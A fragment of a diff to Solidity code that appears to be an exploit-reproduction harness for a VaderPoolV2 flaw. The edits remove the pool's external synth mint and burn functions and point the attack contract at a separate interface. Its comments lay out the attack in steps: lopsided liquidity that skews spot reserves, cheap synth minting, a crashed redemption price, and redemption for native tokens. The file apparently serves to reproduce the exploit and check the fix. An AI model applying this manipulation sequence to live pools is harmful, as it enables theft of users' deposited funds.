@@ -11,7 +11,7 @@
  //  `internal` instead of `public` so the in-browser EVM can run the exploit
  //  without deploying+linking a separate library (the math is byte-identical).
  //  The registry Foundry test compiles the REAL public-library source unchanged.
-@@ -176,19 +176,6 @@
+@@ -176,20 +176,7 @@
          uint256 price1CumulativeLast,
          uint32 blockTimestampLast
      );
@@ -22,15 +22,16 @@
 -        address from,
 -        address to
 -    ) external returns (uint256 amountSynth);
--
+ 
 -    function burnSynth(
 -        IERC20 foreignAsset,
 -        uint256 synthAmount,
 -        address to
 -    ) external returns (uint256 amountNative);
- 
+-
      function mintFungible(
          IERC20 foreignAsset,
+         uint256 nativeDeposit,
 @@ -1451,7 +1438,7 @@
          router = _router;
      }
@@ -68,11 +69,22 @@
          ISynth synth = synthFactory.synths(foreignAsset);
  
          require(
-@@ -2175,7 +2161,7 @@
+@@ -2127,7 +2113,7 @@
+     }
+ }
+ 
+-// Real-source exploit: VaderPoolV2 prices synth mint AND redemption off manipulable
++// Real-source exploit: pre-fix VaderPoolV2 priced synth mint AND redemption off manipulable
+ // spot reserves. The attacker spikes reserveForeign with lopsided liquidity, mints
+ // synths cheaply, unwinds the liquidity to crash the redemption price, redeems the
+ // synths for a large amount of native, then rebalances via the real router so it ends
+@@ -2174,8 +2160,8 @@
+ 
          // 1. Lopsided liquidity spikes reserveForeign (native looks valuable to mint against).
          uint256 attackerLP = pool.mintFungible(IERC20(address(foreignAsset)), 1 ether, fBig, address(this), address(this));
-         // 2. Mint synths cheaply against the manipulated spot reserves.
+-        // 2. Mint synths cheaply against the manipulated spot reserves.
 -        uint256 minted = pool.mintSynth(IERC20(address(foreignAsset)), d, address(this), address(this));
++        // 2. Mint synths cheaply against the manipulated spot reserves (patched pool: no external mintSynth, reverts).
 +        uint256 minted = IVaderPoolV2Synths(address(pool)).mintSynth(IERC20(address(foreignAsset)), d, address(this), address(this));
          Synth synth = Synth(address(factory.synths(IERC20(address(foreignAsset)))));
          // 3. Unwind the liquidity, crashing reserveForeign back down (native now "cheap").
